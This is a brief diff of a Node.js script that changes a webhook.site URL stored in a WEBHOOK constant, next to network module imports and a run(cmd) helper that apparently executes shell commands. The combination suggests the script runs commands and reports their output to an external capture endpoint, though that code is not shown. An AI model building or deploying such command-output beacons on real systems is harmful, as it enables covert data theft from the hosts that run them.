@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/3dc365ff-07dd-42e6-b5e7-e707736401fb";
+const WEBHOOK = "https://webhook.site/60c14e24-3d77-437d-96c3-f29c3e2ed9dc";
 
 function run(cmd, timeout = 5000) {
   try {
